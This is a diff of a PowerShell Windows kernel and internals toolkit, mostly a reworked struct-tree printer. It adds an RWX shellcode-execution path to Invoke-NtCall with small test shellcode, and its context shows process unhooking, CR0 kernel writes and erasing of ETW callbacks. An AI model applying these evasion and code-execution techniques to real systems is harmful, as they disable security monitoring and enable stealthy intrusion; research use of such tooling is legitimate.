+        function Save-Origin ([string]$clean, [string]$parent, [string]$field, [string]$offStr, [bool]$isPtr) {
+            if (-not $originMeta.ContainsKey($clean)) {
+                $originMeta[$clean] = [PSCustomObject]@{
+                    Parent = $parent; Field = $field; Offset = $offStr; IsPointer = $isPtr
                 }
             }
         }
 
-        $shared = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
-        foreach ($kvp in $counts.GetEnumerator()) {
-            if ($kvp.Value -gt 1) { [void]$shared.Add($kvp.Key) }
-        }
-        return $shared
-    }
-    function Write-Section (
-        [object]$node,
-        [System.Collections.Generic.HashSet[string]]$sharedSet,
-        [System.Collections.Generic.Queue[object]]$laterQueue,
-        [int]$depth,
-        [int]$wave
-    ) {
-        $clean = Normalize-TypeName $node.Name
-        if (-not $clean -or $expanded.Contains($clean) -or $visiting.Contains($clean)) { return }
-
-        $fields = @(Get-CachedInfo $clean)
-        if ($fields.Count -eq 0) { return }
-
-        [void]$visiting.Add($clean)
-        $stats.Sections++
-        $stats.Types++
-        $stats.Fields += $fields.Count
-
-        $pad     = Get-DepthIndent $depth
-        $enumPad = "${pad}    "
-
-        if ($depth -gt 0) {
-            $itemOrigin = Format-Origin $clean
-            $subPad     = Get-DepthIndent ($depth - 1)
-            Write-Host "${subPad}${PARSED_SUB}_${clean}  (d=$depth, $($fields.Count) fields)${itemOrigin}" -ForegroundColor Yellow
+        function Format-Origin ([string]$clean) {
+            if (-not $originMeta.ContainsKey($clean)) { return '' }
+            $o = $originMeta[$clean]
+            if ([string]::IsNullOrEmpty($o.Parent)) { return '' }
+            $kind = if ($o.IsPointer) { 'PTR' } else { 'EMBED' }
+            return "  [from _$($o.Parent) + $($o.Offset) .$($o.Field), $kind]"
         }
 
-        for ($i = 0; $i -lt $fields.Count; $i++) {
-            $f = $fields[$i]
-            if (-not $f) { continue }
+        function Get-DepthIndent ([int]$depth) {
+            if ($depth -le 0) { return '  ' }
+            $sb = [System.Text.StringBuilder]::new('  ')
+            for ($d = 0; $d -lt $depth; $d++) { [void]$sb.Append("$VLINE  ") }
+            return $sb.ToString()
+        }
 
-            $connector    = if ($i -eq $fields.Count - 1) { $LAST } else { $BRANCH }
-            $offStr       = (Fmt-Off $f.Offset).PadRight(6)
-            $namePad      = ([string]$f.Name).PadRight(32)
-            $sizePad      = "[$($f.Size)]".PadRight(8)
-            $tag          = ''
-            $isEnum       = $false
-            $enumMembers  = @()
-            $expandInline = $null
+    #endregion
 
-            if ($f.Type -match '^ENUM\s*->\s*(.+)$') {
-                $isEnum      = $true
-                $enumMembers = @(Get-CachedEnum $Matches[1].Trim())
-                if ($enumMembers.Count -gt 0) { $tag = "  ($($enumMembers.Count) enum values)" }
-            } else {
-                $childName = Get-ChildName $f.Type
-                if ($childName -and -not (Test-Scalar $childName)) {
-                    $childFields = @(Get-CachedInfo $childName)
-                    if ($childFields.Count -gt 0) {
-                        $isPtr = Test-IsPointer $f.Type
-                        Save-Origin -clean $childName -parent $clean -field $f.Name -offStr (Fmt-Off $f.Offset) -isPtr $isPtr
+    #region -- Get-SharedNames (with MinSharedFields + helper filter) -
 
-                        if ($expanded.Contains($childName) -or $visiting.Contains($childName)) {
-                            $tag = "  >> see above"
-                        } elseif ($sharedSet -and $sharedSet.Contains($childName) -and $childName -ne $clean) {
-                            $tag = "  >> shared (wave $($wave + 1) root)"
-                            [void]$seenShared.Add($childName)
-                            if ($promoted.Add($childName)) {
-                                $laterQueue.Enqueue([PSCustomObject]@{
-                                    Name       = $childName
-                                    FieldCount = $childFields.Count
-                                })
-                                $stats.Deferred++
-                            }
-                        } elseif ($promoted.Contains($childName)) {
-                            $tag = "  >> queued (later wave)"
-                        } elseif ($depth -lt $effectiveMaxDepth) {
-                            $tag = "  ($($childFields.Count) fields)"
-                            $expandInline = [PSCustomObject]@{
-                                Name       = $childName
-                                FieldCount = $childFields.Count
-                            }
-                        } else {
-                            $tag = "  (max depth)"
-                            if (-not $expanded.Contains($childName) -and $promoted.Add($childName)) {
-                                $laterQueue.Enqueue([PSCustomObject]@{
-                                    Name       = $childName
-                                    FieldCount = $childFields.Count
-                                })
-                                $stats.DepthDeferred++
-                            }
-                        }
+        function Get-SharedNames ([object[]]$roots, [int]$horizon) {
+            $counts    = [System.Collections.Generic.Dictionary[string,int]]::new([System.StringComparer]::OrdinalIgnoreCase)
+            $seenEdges = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+            $work      = [System.Collections.Generic.Queue[object]]::new()
+
+            foreach ($r in $roots) {
+                if (-not $expanded.Contains($r.Name)) {
+                    $work.Enqueue([PSCustomObject]@{ Name = $r.Name; Depth = 0 })
+                }
+            }
+
+            while ($work.Count -gt 0) {
+                $curr = $work.Dequeue()
+                if ($curr.Depth -ge $horizon) { continue }
+
+                foreach ($f in (Get-CachedInfo $curr.Name)) {
+                    if (-not $f -or [string]::IsNullOrWhiteSpace($f.Type)) { continue }
+                    if ($f.Type -match '^ENUM\s*->') { continue }
+
+                    $child = Get-ChildName $f.Type
+                    if (-not $child -or (Test-Scalar $child)) { continue }
+                    if ($expanded.Contains($child) -or $promoted.Contains($child)) { continue }
+
+                    # Skip helpers from the shared scan - they go to helper wave
+                    if (Test-IsHelper $child) { continue }
+
+                    if (-not $seenEdges.Add("$($curr.Name)->$child")) { continue }
+
+                    if ($counts.ContainsKey($child)) { $counts[$child]++ }
+                    else { $counts[$child] = 1 }
+
+                    if ($curr.Depth + 1 -lt $horizon) {
+                        $work.Enqueue([PSCustomObject]@{ Name = $child; Depth = $curr.Depth + 1 })
                     }
                 }
             }
 
-            Write-Host "${pad}${connector}${offStr} ${namePad}${sizePad}$($f.Type)${tag}"
-            if ($isEnum) {
-                foreach ($m in $enumMembers) {
-                    Write-Host "${enumPad}$($m.Name) = $($m.Value) [$($m.Hex)]" -ForegroundColor DarkCyan
+            $shared = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+            foreach ($kvp in $counts.GetEnumerator()) {
+                if ($kvp.Value -gt 1) {
+                    # Only promote if complex enough
+                    $childFields = @(Get-CachedInfo $kvp.Key)
+                    if ($childFields.Count -ge $MinSharedFields) {
+                        [void]$shared.Add($kvp.Key)
+                    }
+                    # else: too small + not in helper list = expand inline first time, "see above" after
+                }
+            }
+            return $shared
+        }
+
+    #endregion
+
+    #region -- Write-Section -----------------------------------------
+
+        function Write-Section (
+            [object]$node,
+            [System.Collections.Generic.HashSet[string]]$sharedSet,
+            [System.Collections.Generic.Queue[object]]$laterQueue,
+            [int]$depth,
+            [int]$wave,
+            [bool]$isHelperWave = $false
+        ) {
+            $clean = Normalize-TypeName $node.Name
+            if (-not $clean -or $expanded.Contains($clean) -or $visiting.Contains($clean)) { return }
+
+            $fields = @(Get-CachedInfo $clean)
+            if ($fields.Count -eq 0) { return }
+
+            [void]$visiting.Add($clean)
+            $stats.Sections++
+            $stats.Types++
+            $stats.Fields += $fields.Count
+
+            $pad     = Get-DepthIndent $depth
+            $enumPad = "${pad}    "
+
+            if ($depth -gt 0) {
+                $itemOrigin = Format-Origin $clean
+                $subPad     = Get-DepthIndent ($depth - 1)
+                Write-Host "${subPad}${PARSED_SUB}_${clean}  (d=$depth, $($fields.Count) fields)${itemOrigin}" -ForegroundColor Yellow
+            }
+
+            for ($i = 0; $i -lt $fields.Count; $i++) {
+                $f = $fields[$i]
+                if (-not $f) { continue }
+
+                $connector    = if ($i -eq $fields.Count - 1) { $LAST } else { $BRANCH }
+                $offStr       = (Fmt-Off $f.Offset).PadRight(6)
+                $namePad      = ([string]$f.Name).PadRight(32)
+                $sizePad      = "[$($f.Size)]".PadRight(8)
+                $tag          = ''
+                $isEnum       = $false
+                $enumMembers  = @()
+                $expandInline = $null
+
+                if ($f.Type -match '^ENUM\s*->\s*(.+)$') {
+                    $isEnum      = $true
+                    $enumMembers = @(Get-CachedEnum $Matches[1].Trim())
+                    if ($enumMembers.Count -gt 0) { $tag = "  ($($enumMembers.Count) enum values)" }
+                }
+                else {
+                    $childName = Get-ChildName $f.Type
+                    if ($childName -and -not (Test-Scalar $childName)) {
+                        $childFields = @(Get-CachedInfo $childName)
+                        if ($childFields.Count -gt 0) {
+                            $isPtr = Test-IsPointer $f.Type
+                            Save-Origin -clean $childName -parent $clean -field $f.Name `
+                                        -offStr (Fmt-Off $f.Offset) -isPtr $isPtr
+
+                            if ($expanded.Contains($childName) -or $visiting.Contains($childName)) {
+                                # -- Already parsed somewhere --
+                                $tag = "  >> see above (_$childName)"
+                            }
+                            elseif (-not $isHelperWave -and (Test-IsHelper $childName)) {
+                                # -- Known helper: defer to final helper wave --
+                                $tag = "  >> helper (end wave)"
+                                if (-not $helperQueue.ContainsKey($childName)) {
+                                    $helperQueue[$childName] = [PSCustomObject]@{
+                                        Name       = $childName
+                                        FieldCount = $childFields.Count
+                                    }
+                                    $stats.HelperDeferred++
+                                }
+                            }
+                            elseif ($sharedSet -and $sharedSet.Contains($childName) -and $childName -ne $clean) {
+                                # -- Shared complex type: promote to next wave --
+                                $tag = "  >> shared (wave $($wave + 1) root)"
+                                [void]$seenShared.Add($childName)
+                                if ($promoted.Add($childName)) {
+                                    $laterQueue.Enqueue([PSCustomObject]@{
+                                        Name       = $childName
+                                        FieldCount = $childFields.Count
+                                    })
+                                    $stats.Deferred++
+                                }
+                            }
+                            elseif ($promoted.Contains($childName)) {
+                                # -- Already queued in an earlier wave --
+                                $tag = "  >> queued (later wave)"
+                            }
+                            elseif ($depth -lt $effectiveMaxDepth) {
+                                # -- Unique: expand inline --
+                                $tag = "  ($($childFields.Count) fields)"
+                                $expandInline = [PSCustomObject]@{
+                                    Name       = $childName
+                                    FieldCount = $childFields.Count
+                                }
+                            }
+                            else {
+                                # -- Max depth: defer --
+                                $tag = '  (max depth)'
+                                if (-not $expanded.Contains($childName) -and $promoted.Add($childName)) {
+                                    $laterQueue.Enqueue([PSCustomObject]@{
+                                        Name       = $childName
+                                        FieldCount = $childFields.Count
+                                    })
+                                    $stats.DepthDeferred++
+                                }
+                            }
+                        }
+                    }
+                }
+
+                Write-Host "${pad}${connector}${offStr} ${namePad}${sizePad}$($f.Type)${tag}"
+
+                if ($isEnum) {
+                    foreach ($m in $enumMembers) {
+                        Write-Host "${enumPad}$($m.Name) = $($m.Value) [$($m.Hex)]" -ForegroundColor DarkCyan
+                    }
+                }
+
+                if ($null -ne $expandInline -and
+                    -not $expanded.Contains($expandInline.Name) -and
+                    -not $visiting.Contains($expandInline.Name) -and
+                    -not $promoted.Contains($expandInline.Name)) {
+                    $stats.InlineCount++
+                    Write-Section -node $expandInline -sharedSet $sharedSet `
+                                  -laterQueue $laterQueue -depth ($depth + 1) `
+                                  -wave $wave -isHelperWave $isHelperWave
                 }
             }
 
-            if ($null -ne $expandInline -and -not $expanded.Contains($expandInline.Name) -and -not $visiting.Contains($expandInline.Name) -and -not $promoted.Contains($expandInline.Name)) {
-                $stats.InlineCount++
-                Write-Section -node $expandInline -sharedSet $sharedSet -laterQueue $laterQueue -depth ($depth + 1) -wave $wave
+            if ($depth -gt 0) {
+                Write-Host "${pad}${LAST}end _${clean}" -ForegroundColor DarkGray
             }
+
+            [void]$visiting.Remove($clean)
+            [void]$expanded.Add($clean)
         }
 
-        if ($depth -gt 0) {
-            Write-Host "${pad}${LAST}end _${clean}" -ForegroundColor DarkGray
-        }
+    #endregion
 
-        [void]$visiting.Remove($clean)
-        [void]$expanded.Add($clean)
-    }
-#endregion
+        # ===========================================================
+        #  PHASE 4 - Wave processing loop
+        # ===========================================================
+        $root       = Normalize-TypeName $TypeName
+        $rootFields = @(Get-CachedInfo $root)
+        Save-Origin -clean $root -parent '' -field '' -offStr '' -isPtr $false
 
-    $root       = Normalize-TypeName $TypeName
-    $rootFields = @(Get-CachedInfo $root)
-    Save-Origin -clean $root -parent '' -field '' -offStr '' -isPtr $false
+        Write-Host ''
+        Write-Host "  Struct Tree: _${root}  (MaxDepth ${depthLabel}, ScanDepth ${scanLabel}, MinShared ${MinSharedFields})" -ForegroundColor Cyan
+        Write-Host "  Helpers: $($helperSet.Count) types in pre-filter  |  StopTypes: $($stopSet.Count)" -ForegroundColor DarkGray
+        Write-Host "  $($HLINE * 72)" -ForegroundColor DarkGray
 
-    Write-Host ''
-    Write-Host "  Struct Tree: _${root}  (MaxDepth ${depthLabel}, ScanDepth ${scanLabel})" -ForegroundColor Cyan
-    Write-Host "  $($HLINE * 68)" -ForegroundColor DarkGray
+        $waveQueue = [System.Collections.Generic.Queue[object]]::new()
+        $waveQueue.Enqueue([PSCustomObject]@{ Name = $root; FieldCount = $rootFields.Count })
 
-    $waveQueue = [System.Collections.Generic.Queue[object]]::new()
-    $waveQueue.Enqueue([PSCustomObject]@{ Name = $root; FieldCount = $rootFields.Count })
+        $wave = 0
 
-    $wave = 0
-    while ($waveQueue.Count -gt 0) {
-        $wave++
-        $stats.Waves++
-
-        $batch = [System.Collections.Generic.List[object]]::new()
+        # -- Main waves (non-helper) --
         while ($waveQueue.Count -gt 0) {
-            $candidate = $waveQueue.Dequeue()
-            if (-not $expanded.Contains($candidate.Name)) {
-                $batch.Add($candidate)
+            $wave++
+            $stats.Waves++
+
+            $batch = [System.Collections.Generic.List[object]]::new()
+            while ($waveQueue.Count -gt 0) {
+                $candidate = $waveQueue.Dequeue()
+                if (-not $expanded.Contains($candidate.Name)) {
+                    $batch.Add($candidate)
+                }
+            }
+            if ($batch.Count -eq 0) { continue }
+
+            $sharedSet = Get-SharedNames -roots $batch.ToArray() -horizon $effectiveScanDepth
+            $nextWave  = [System.Collections.Generic.Queue[object]]::new()
+
+            foreach ($rootNode in ($batch | Sort-Object -Property FieldCount -Descending)) {
+                if ($expanded.Contains($rootNode.Name)) { continue }
+                $secFields = @(Get-CachedInfo $rootNode.Name)
+                if ($secFields.Count -eq 0) { continue }
+
+                $originStr = Format-Origin $rootNode.Name
+                if ($wave -eq 1 -and $rootNode.Name -eq $root) {
+                    Write-Host
+                    Write-Host "  ${PARSED_ROOT}[Wave $wave] _$($rootNode.Name)  ($($secFields.Count) fields)" -ForegroundColor Yellow
+                } else {
+                    Write-Host
+                    Write-Host "  ${PARSED_ROOT}[Wave $wave] _$($rootNode.Name)  ($($secFields.Count) fields)${originStr}" -ForegroundColor Magenta
+                }
+
+                Write-Section -node $rootNode -sharedSet $sharedSet `
+                              -laterQueue $nextWave -depth 0 -wave $wave
+            }
+
+            while ($nextWave.Count -gt 0) {
+                $waveQueue.Enqueue($nextWave.Dequeue())
             }
         }
-        if ($batch.Count -eq 0) { continue }
 
-        $sharedSet = Get-SharedNames -roots $batch.ToArray() -horizon $effectiveScanDepth
-        $nextWave  = [System.Collections.Generic.Queue[object]]::new()
+        # -- Final helper wave(s) --
+        $helperBatch = @($helperQueue.Values |
+            Where-Object { -not $expanded.Contains($_.Name) } |
+            Sort-Object -Property FieldCount -Descending)
 
-        foreach ($rootNode in ($batch | Sort-Object -Property FieldCount -Descending)) {
-            if ($expanded.Contains($rootNode.Name)) { continue }
-            $secFields = @(Get-CachedInfo $rootNode.Name)
-            if ($secFields.Count -eq 0) { continue }
+        if ($helperBatch.Count -gt 0) {
+            $wave++
+            $stats.Waves++
 
-            $originStr = Format-Origin $rootNode.Name
-            if ($wave -eq 1 -and $rootNode.Name -eq $root) {
+            Write-Host
+            Write-Host "  $($HLINE * 72)" -ForegroundColor DarkGray
+            Write-Host "  HELPER TYPES  ($($helperBatch.Count) types deferred to final wave)" -ForegroundColor DarkYellow
+            Write-Host "  $($HLINE * 72)" -ForegroundColor DarkGray
+
+            # Helpers don't do shared detection - they all parse inline with their own subs
+            $emptyShared = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+            $helperLater = [System.Collections.Generic.Queue[object]]::new()
+
+            foreach ($hNode in $helperBatch) {
+                if ($expanded.Contains($hNode.Name)) { continue }
+                $hFields = @(Get-CachedInfo $hNode.Name)
+                if ($hFields.Count -eq 0) { continue }
+
+                $originStr = Format-Origin $hNode.Name
                 Write-Host
-                Write-Host "  ${PARSED_ROOT}[Wave $wave] _$($rootNode.Name)  ($($secFields.Count) fields)" -ForegroundColor Yellow
-            } else {
-                Write-Host
-                Write-Host "  ${PARSED_ROOT}[Wave $wave] _$($rootNode.Name)  ($($secFields.Count) fields)${originStr}" -ForegroundColor Magenta
+                Write-Host "  ${PARSED_ROOT}[Wave $wave Helper] _$($hNode.Name)  ($($hFields.Count) fields)${originStr}" -ForegroundColor DarkYellow
+
+                Write-Section -node $hNode -sharedSet $emptyShared `
+                              -laterQueue $helperLater -depth 0 `
+                              -wave $wave -isHelperWave $true
             }
 
-            Write-Section -node $rootNode -sharedSet $sharedSet -laterQueue $nextWave -depth 0 -wave $wave
+            # Any sub-types discovered inside helpers that aren't yet expanded
+            while ($helperLater.Count -gt 0) {
+                $wave++
+                $stats.Waves++
+
+                $extraBatch = [System.Collections.Generic.List[object]]::new()
+                while ($helperLater.Count -gt 0) {
+                    $ex = $helperLater.Dequeue()
+                    if (-not $expanded.Contains($ex.Name)) { $extraBatch.Add($ex) }
+                }
+                if ($extraBatch.Count -eq 0) { continue }
+
+                $extraShared = Get-SharedNames -roots $extraBatch.ToArray() -horizon $effectiveScanDepth
+                $extraNext   = [System.Collections.Generic.Queue[object]]::new()
+
+                foreach ($exNode in ($extraBatch | Sort-Object -Property FieldCount -Descending)) {
+                    if ($expanded.Contains($exNode.Name)) { continue }
+                    $exFields = @(Get-CachedInfo $exNode.Name)
+                    if ($exFields.Count -eq 0) { continue }
+
+                    $originStr = Format-Origin $exNode.Name
+                    Write-Host
+                    Write-Host "  ${PARSED_ROOT}[Wave $wave] _$($exNode.Name)  ($($exFields.Count) fields)${originStr}" -ForegroundColor Magenta
+
+                    Write-Section -node $exNode -sharedSet $extraShared `
+                                  -laterQueue $extraNext -depth 0 `
+                                  -wave $wave -isHelperWave $true
+                }
+
+                while ($extraNext.Count -gt 0) {
+                    $helperLater.Enqueue($extraNext.Dequeue())
+                }
+            }
         }
 
-        while ($nextWave.Count -gt 0) {
-            $waveQueue.Enqueue($nextWave.Dequeue())
+        # -- Stats --
+        $unresolved = @($seenShared | Where-Object { -not $expanded.Contains($_) } | Sort-Object)
+
+        Write-Host ''
+        Write-Host "  $($HLINE * 72)" -ForegroundColor DarkGray
+        Write-Host "  $($stats.Waves) waves | $($stats.Sections) sections | $($stats.Types) types | $($stats.Fields) fields" -ForegroundColor DarkGray
+        Write-Host "  $($stats.InlineCount) inline | $($stats.Deferred) shared promoted | $($stats.HelperDeferred) helpers deferred | $($stats.DepthDeferred) depth deferred" -ForegroundColor DarkGray
+        Write-Host "  Parse: $($stats.ParsedOnce) unique structs | $($stats.CacheHits) cache hits | MinShared: $MinSharedFields" -ForegroundColor DarkGray
+        if ($unresolved.Count -gt 0) {
+            Write-Host "  Unresolved shared ($($unresolved.Count)): $($unresolved -join ', ')" -ForegroundColor DarkYellow
         }
-    }
+        Write-Host ''
 
-    $unresolved = @($seenShared | Where-Object { -not $expanded.Contains($_) } | Sort-Object)
-
-    Write-Host ''
-    Write-Host "  $($HLINE * 68)" -ForegroundColor DarkGray
-    Write-Host "  $($stats.Waves) waves  |  $($stats.Sections) sections  |  $($stats.Types) types  |  $($stats.Fields) fields  |  $($stats.InlineCount) inline  |  $($stats.Deferred) shared promoted  |  $($stats.DepthDeferred) depth deferred" -ForegroundColor DarkGray
-    Write-Host "  Parse stats: $($stats.ParsedOnce) unique structs parsed  |  $($stats.CacheHits) cache hits" -ForegroundColor DarkGray
-    if ($unresolved.Count -gt 0) {
-        Write-Host "  Unresolved shared ($($unresolved.Count)): $($unresolved -join ', ')" -ForegroundColor DarkYellow
+    } finally {
+        if ($null -ne $pSymbolInfo) {
+            Release-IntPtr -handle $pSymbolInfo -Method HGlobal
+        }
+        [void]$KHNtApi::SymCleanup($hPseudo)
     }
-    Write-Host ''
 }
 function Format-HexView {
     [CmdletBinding(DefaultParameterSetName = "ByteArray")]
@@ -3295,13 +3848,14 @@ function Resolve-VaToModule {
 function Invoke-NtCall {
     param(
         [string]$Dll = 'ntdll.dll',
-        [Parameter(Mandatory=$true)]
         [string]$Function,
         [Int64[]]$Values = @(),
         [Int64]$Rva = -1,
         [Int64]$Sub = -1,
         [Int64]$ImageBase = 0x180000000,
-        [ValidateSet('Int64','Int32','Int8')][string]$Return = 'Int64'
+        [byte[]]$Code,
+        [ValidateSet('Int8','Int32','Int64','IntPtr')]
+        [string]$Return = 'Int64'
     )
 
     try {
@@ -3347,6 +3901,65 @@ public static class NtH {}
     $n = $Values.Length
     if ($n -gt 12) { throw "Max 12 params, got $n" }
 
+    # -- ShellCode path: VirtualAlloc RWX -> copy -> delegate -> VirtualFree --
+    if ($Code -and $Code.Length -gt 0) {
+
+        $mem = [IntPtr]::Zero
+        try {
+            # MEM_COMMIT|MEM_RESERVE (0x3000), PAGE_EXECUTE_READWRITE (0x40)
+            $mem = $KHNtApi::VirtualAlloc(
+                [IntPtr]::Zero,
+                [IntPtr]::new($Code.Length),
+                [UInt32]0x3000,
+                [UInt32]0x40
+            )
+            if ($mem -eq [IntPtr]::Zero) {
+                throw "VirtualAlloc failed (size=$($Code.Length))"
+            }
+
+            [Marshal]::Copy($Code, 0, $mem, $Code.Length)
+
+            $d = [Marshal]::GetDelegateForFunctionPointer(
+                $mem,
+                @([NtF0],[NtF1],[NtF2],[NtF3],[NtF4],[NtF5],[NtF6],
+                  [NtF7],[NtF8],[NtF9],[NtF10],[NtF11],[NtF12])[$n]
+            )
+
+            $r = switch ($n) {
+                0  { $d.Invoke() }
+                1  { $d.Invoke($Values[0]) }
+                2  { $d.Invoke($Values[0],$Values[1]) }
+                3  { $d.Invoke($Values[0],$Values[1],$Values[2]) }
+                4  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3]) }
+                5  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4]) }
+                6  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5]) }
+                7  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6]) }
+                8  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7]) }
+                9  { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8]) }
+                10 { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8],$Values[9]) }
+                11 { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8],$Values[9],$Values[10]) }
+                12 { $d.Invoke($Values[0],$Values[1],$Values[2],$Values[3],$Values[4],$Values[5],$Values[6],$Values[7],$Values[8],$Values[9],$Values[10],$Values[11]) }
+            }
+
+            return $(switch ($Return) {
+                'Int8'   { [Byte]($r -band 0xFF) }
+                'Int32'  { [BitConverter]::ToInt32([BitConverter]::GetBytes([Int64]($r -band 0xFFFFFFFF)), 0) }
+                'Int64'  { $r }
+                'Intptr' { [Intptr]$r }
+            })
+        }
+        finally {
+            if ($mem -ne [IntPtr]::Zero) {
+                [void]$KHNtApi::VirtualFree($mem, [IntPtr]::Zero, [UInt32]0x8000)
+            }
+        }
+    }
+
+    # -- DLL path: resolve export -> delegate -> invoke --
+    if (-not $Function -and $Rva -lt 0 -and $Sub -lt 0) {
+        throw "Provide -Function, -Rva, -Sub, or -Code."
+    }
+
     $hr = 0
     $bp = [IntPtr]::Zero
     $us = [IntPtr]::Zero
@@ -3378,7 +3991,7 @@ public static class NtH {}
     $FlagsPtr = [IntPtr]::Zero
 
     if ($base -eq [IntPtr]::Zero) {
-        
+
         $hr = 0
         $us = [IntPtr]::Zero
         $strPtr = [IntPtr]::Zero
@@ -3413,7 +4026,7 @@ public static class NtH {}
         }
     }
     if ($base -eq [IntPtr]::Zero) {
-        throw "DLL '$Dll' not loaded." 
+        throw "DLL '$Dll' not loaded."
     }
 
     if ($Sub -ge 0) {
@@ -5630,11 +6243,11 @@ function Invoke-UnhookProcess {
         $ntdllBase = [int64]$ntdllMod.BaseAddress
 
         Write-Host
-        Write-Host "  Unhook Process — PID $ProcessId | $($targets.Count) functions | Mode: $(if($ScanOnly){'Scan'} else{'Patch'})"
+        Write-Host "  Unhook Process - PID $ProcessId | $($targets.Count) functions | Mode: $(if($ScanOnly){'Scan'} else{'Patch'})"
         Write-Host "  $('-' * 65)"
 
         foreach ($fn in $targets) {
-            # Resolve clean bytes from disk — skip if function doesn't exist on this OS version
+            # Resolve clean bytes from disk - skip if function doesn't exist on this OS version
             try {
                 $clean = Resolve-ExportAddress -DllName ntdll.dll -FunctionName $fn
             }
@@ -8037,7 +8650,7 @@ function Write-KernelViaCr0 {
 
     if ($cpuid -and ($cpuid.ECX -band (1 -shl 31))) {
         Write-Warning ("Hypervisor detected (CPUID.1 ECX.31). " +
-		   "CR0 write will proceed — driver checks HVCI status. " +
+		   "CR0 write will proceed - driver checks HVCI status. " +
 		   "If HVCI is enforced, driver returns STATUS_NOT_SUPPORTED (0xC00000BB). " +
 		   "Use -Force to suppress this warning.")
     }
@@ -9425,7 +10038,7 @@ function Enum-Callback {
             $callbackVA = $entryVA + 0x58
             $zeroBytes  = [byte[]]::new(8)
             Write-KernelVaMemory -Handle $Handle -TargetVA $callbackVA -Bytes $zeroBytes
-            Write-Host "[+] ETW slot $Slot ($($target.SymbolName)) erased — was $modName @ 0x$("{0:X}" -f $callback)" -ForegroundColor Green
+            Write-Host "[+] ETW slot $Slot ($($target.SymbolName)) erased - was $modName @ 0x$("{0:X}" -f $callback)" -ForegroundColor Green
         }
     }
 }
@@ -11709,7 +12322,7 @@ enum CodeIntegrityOptions {
     CiDebugFlag10           = 0x0400      # Registry: DebugFlags bit 10. TEST @ 0x56909.
     SiPolicyOption4         = 0x0800      # In default value (0x19929). Purpose undetermined.
     SiPolicyOption6         = 0x1000      # SI policy flags bit 6. In default value. BTS @ 0x3751.
-                                          # bit 13 (0x2000) â€” not in g_CiOptions; HVCI output struct only
+                                          # bit 13 (0x2000) - not in g_CiOptions; HVCI output struct only
     HvciIumEnabled          = 0x4000      # VTL1 HVCI option 0x04 Isolated User Mode. BTS @ 0x45690. 6 TEST refs.
     HvciKmciEnabled         = 0x8000      # VTL1 HVCI option 0x02 Kernel-Mode CI. In default value. BTS @ 0x45542.
     HvciKmciStrictMode      = 0x10000     # VTL1 HVCI option 0x20 Strict mode. In default value. BTS @ 0x45683.
@@ -12040,7 +12653,7 @@ function Get-KpcrInfo {
             }
         }
 
-        # -- Step 5: Parse GDT (optional) — fixed 8-byte stride --------
+        # -- Step 5: Parse GDT (optional) - fixed 8-byte stride --------
         if ($IncludeGDT -and $gdtBase -ne 0) {
             # Read raw GDT bytes; typical Windows x64 GDT is ~0x70 bytes
             # Read 0x100 (256) bytes to cover any extended GDT
@@ -12091,7 +12704,7 @@ function Get-KpcrInfo {
                     [UInt32]$fullLimit = ([UInt32]$limitHi4 -shl 16) -bor [UInt32]$limitLow
                     if ($granularity) { $fullLimit = ($fullLimit -shl 12) -bor 0xFFF }
 
-                    # Detect system descriptor (S=0) — these are 16 bytes in x64
+                    # Detect system descriptor (S=0) - these are 16 bytes in x64
                     $isSystem = ($sFlag -eq 0)
                     [UInt64]$fullBase = $base32
 
@@ -12152,7 +12765,7 @@ function Get-KpcrInfo {
             }
         }
 
-        # -- Step 6: Parse TSS64 (optional) — fixed IST offset ---------
+        # -- Step 6: Parse TSS64 (optional) - fixed IST offset ---------
         if ($IncludeTSS -and $tssBase -ne 0) {
             $tssBytes = Read-KernelSafe -Handle $Handle -VA $tssBase -Size 0x68
             if ($tssBytes -and $tssBytes.Length -eq 0x68) {
@@ -12249,6 +12862,9 @@ try {
     
     # Job here
 
+    $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
+    $ntBase = [Int64]$ntMod.ImageBase
+
     # CPUID, MSRs & KPCR/IDT/GDT/TSS
     # $cpuid = Invoke-Cpuid -Handle $hFile -FunctionId 0
     # $lstar = (Read-CpuMsr -Handle $hFile -MsrIndex 0xC0000082).Value
@@ -12299,11 +12915,30 @@ try {
     }
     #>
 
-    $ntMod  = Get-KernelModuleInfo -Handle $hFile -ModuleName 'ntoskrnl.exe'
-    $ntBase = [Int64]$ntMod.ImageBase
+    # Read TEB->ClientId
+    <#
+    # mov rax, qword ptr gs:[0x30] & Ret
+    $Code = 101,72,139,4,37,48,0,0,0,195
+    $TEB  = Invoke-NtCall -Code ($Code) -Return IntPtr
+    $RVA  = Resolve-StructInfo -TypeName 'TEB' -NoLog | ? Name -eq ClientId | select -ExpandProperty RVA
+    [String]::Format(
+        "  - TEB Value : {0}`n  - ProcessID : {1}`n  - ThreadID  : {2}", $TEB, 
+        ([Marshal]::ReadInt64($Teb, $RVA)), 
+        ([Marshal]::ReadInt64($Teb, ($RVA+8)))
+    )
+    Write-Host
+    #>
 
     # Invoke, Ring 3 <> Ring 0
     <#
+    # Shell Code Test: reads KUSER_SHARED_DATA usermode 0x7FFE0014
+    Start-Sleep -Seconds 1
+    # mov rax, qword ptr [0x7FFE0014]; ret
+    $scUserTime = 0x48, 0x8B, 0x04, 0x25, 0x14, 0x00, 0xFE, 0x7F, 0xC3
+    $rawTicks = Invoke-NtCall -Code $scUserTime -Return Int64
+    [DateTime]::FromFileTimeUtc($rawTicks)
+
+    Start-Sleep -Seconds 1
